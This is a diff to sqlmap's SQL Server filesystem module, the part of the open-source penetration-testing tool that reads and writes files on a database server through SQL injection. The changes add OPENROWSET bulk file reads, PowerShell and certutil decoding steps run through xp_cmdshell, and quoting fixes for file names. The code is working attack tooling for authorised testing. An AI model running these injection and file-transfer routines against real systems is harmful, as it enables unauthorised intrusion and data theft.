@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -9,6 +9,8 @@ import codecs
 import ntpath
 import os
 
+from lib.core.agent import agent
+from lib.core.common import Backend
 from lib.core.common import checkFile
 from lib.core.common import getLimitRange
 from lib.core.common import isNumPosStrValue
@@ -93,12 +95,18 @@ class Filesystem(GenericFilesystem):
         txtTbl = self.fileTblName
         hexTbl = "%s%shex" % (self.fileTblName, randomStr())
 
-        self.createSupportTbl(txtTbl, self.tblField, "text")
+        # Note: BULK INSERT is only used on version without OPENROWSET(BULK ...), as it converts UTF-16 files and drops trailing NUL byte(s)
+        blob = not Backend.isVersionWithin(("2000",))
+
+        self.createSupportTbl(txtTbl, self.tblField, "VARBINARY(MAX)" if blob else "text")
         inject.goStacked("DROP TABLE %s" % hexTbl)
         inject.goStacked("CREATE TABLE %s(id INT IDENTITY(1, 1) PRIMARY KEY, %s %s)" % (hexTbl, self.tblField, "VARCHAR(4096)"))
 
         logger.debug("loading the content of file '%s' into support table" % remoteFile)
-        inject.goStacked("BULK INSERT %s FROM '%s' WITH (CODEPAGE='RAW', FIELDTERMINATOR='%s', ROWTERMINATOR='%s')" % (txtTbl, remoteFile, randomStr(10), randomStr(10)), silent=True)
+        if blob:
+            inject.goStacked(agent.runAsDBMSUser("INSERT INTO %s(%s) SELECT %s FROM OPENROWSET(BULK '%s', SINGLE_BLOB) AS %s(%s)" % (self.getFullTblName(txtTbl), self.tblField, self.tblField, remoteFile, txtTbl, self.tblField)), silent=True)
+        else:
+            inject.goStacked("BULK INSERT %s FROM '%s' WITH (CODEPAGE='RAW', FIELDTERMINATOR='%s', ROWTERMINATOR='%s')" % (txtTbl, remoteFile, randomStr(10), randomStr(10)), silent=True)
 
         # Reference: https://web.archive.org/web/20120211184457/http://support.microsoft.com/kb/104829
         binToHexQuery = """DECLARE @charset VARCHAR(16)
@@ -150,6 +158,8 @@ class Filesystem(GenericFilesystem):
             count = inject.getValue("SELECT COUNT(*) FROM %s" % (hexTbl), resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
 
             if not isNumPosStrValue(count):
+                inject.goStacked("DROP TABLE %s" % hexTbl)
+
                 errMsg = "unable to retrieve the content of the "
                 errMsg += "file '%s'" % remoteFile
                 raise SqlmapNoneDataException(errMsg)
@@ -192,16 +202,16 @@ class Filesystem(GenericFilesystem):
 
         psString = "$Base64 = Get-Content -Path \"%s\"; " % encodedBase64FilePath
         psString += "$Base64 = $Base64 -replace \"`t|`n|`r\",\"\"; $Content = "
-        psString += "[System.Convert]::FromBase64String($Base64); Set-Content "
-        psString += "-Path \"%s\" -Value $Content -Encoding Byte" % remoteFile
+        psString += "[System.Convert]::FromBase64String($Base64); "
+        psString += "[System.IO.File]::WriteAllBytes($args[0], $Content)"  # Note: Set-Content doesn't create an empty file
 
         logger.debug("uploading the PowerShell base64-decoding script to %s" % randPSScriptPath)
         self.xpCmdshellWriteFile(psString, tmpPath, randPSScript)
 
-        logger.debug("executing the PowerShell base64-decoding script to write the %s file, please wait.." % remoteFile)
+        logger.debug("executing the PowerShell base64-decoding script to write the file '%s', please wait.." % remoteFile)
 
         commands = (
-            "powershell -ExecutionPolicy ByPass -File \"%s\"" % randPSScriptPath,
+            "powershell -ExecutionPolicy ByPass -File \"%s\" \"%s\"" % (randPSScriptPath, remoteFile),
             "del /F /Q \"%s\"" % encodedBase64FilePath,
             "del /F /Q \"%s\"" % randPSScriptPath
         )
@@ -227,8 +237,8 @@ class Filesystem(GenericFilesystem):
 
             commands = (
                 "cd \"%s\"" % tmpPath,
-                "ren %s %s" % (chunkName, remoteFileName),
-                "move /Y %s %s" % (remoteFileName, remoteFile)
+                "ren %s \"%s\"" % (chunkName, remoteFileName),
+                "move /Y \"%s\" \"%s\"" % (remoteFileName, remoteFile)
             )
 
             self.execCmd(" & ".join(command for command in commands))
@@ -245,10 +255,10 @@ class Filesystem(GenericFilesystem):
 
                 if i == 0:
                     debugMsg = "renaming chunk "
-                    copyCmd = "ren %s %s" % (chunkName, remoteFileName)
+                    copyCmd = "ren %s \"%s\"" % (chunkName, remoteFileName)
                 else:
                     debugMsg = "appending chunk "
-                    copyCmd = "copy /B /Y %s+%s %s" % (remoteFileName, chunkName, remoteFileName)
+                    copyCmd = "copy /B /Y \"%s\"+%s \"%s\"" % (remoteFileName, chunkName, remoteFileName)
 
                 debugMsg += "%s\\%s to %s file %s\\%s" % (tmpPath, chunkName, fileType, tmpPath, remoteFileName)
                 logger.debug(debugMsg)
@@ -265,13 +275,13 @@ class Filesystem(GenericFilesystem):
 
             commands = (
                 "cd \"%s\"" % tmpPath,
-                "move /Y %s %s" % (remoteFileName, remoteFile)
+                "move /Y \"%s\" \"%s\"" % (remoteFileName, remoteFile)
             )
 
             self.execCmd(" & ".join(command for command in commands))
 
     def _stackedWriteFileVbs(self, tmpPath, localFileContent, remoteFile, fileType):
-        infoMsg = "using a custom visual basic script to write the "
+        infoMsg = "using a custom Visual Basic script to write the "
         infoMsg += "%s file content to file '%s', please wait.." % (fileType, remoteFile)
         logger.info(infoMsg)
 
@@ -337,13 +347,15 @@ class Filesystem(GenericFilesystem):
         vbs = codecs.decode(vbs, "rot13")
         vbs = vbs.replace("    ", "")
         vbs = vbs % (randFilePath, remoteFile)
+        chunkMaxSize = 500  # Note: longer lines wouldn't fit into the command line
         encodedFileContent = encodeBase64(localFileContent, binary=False)
+        splittedEncodedFileContent = '\n'.join([encodedFileContent[i:i + chunkMaxSize] for i in xrange(0, len(encodedFileContent), chunkMaxSize)])
 
         logger.debug("uploading the file base64-encoded content to %s, please wait.." % randFilePath)
 
-        self.xpCmdshellWriteFile(encodedFileContent, tmpPath, randFile)
+        self.xpCmdshellWriteFile(splittedEncodedFileContent, tmpPath, randFile)
 
-        logger.debug("uploading a visual basic decoder stub %s\\%s, please wait.." % (tmpPath, randVbs))
+        logger.debug("uploading a Visual Basic decoder stub to %s\\%s, please wait.." % (tmpPath, randVbs))
 
         self.xpCmdshellWriteFile(vbs, tmpPath, randVbs)
 
@@ -378,7 +390,7 @@ class Filesystem(GenericFilesystem):
 
         commands = (
             "cd \"%s\"" % tmpPath,
-            "certutil -f -decode %s %s" % (randFile, remoteFile),
+            "certutil -f -decode %s \"%s\"" % (randFile, remoteFile),
             "del /F /Q %s" % randFile
         )
 
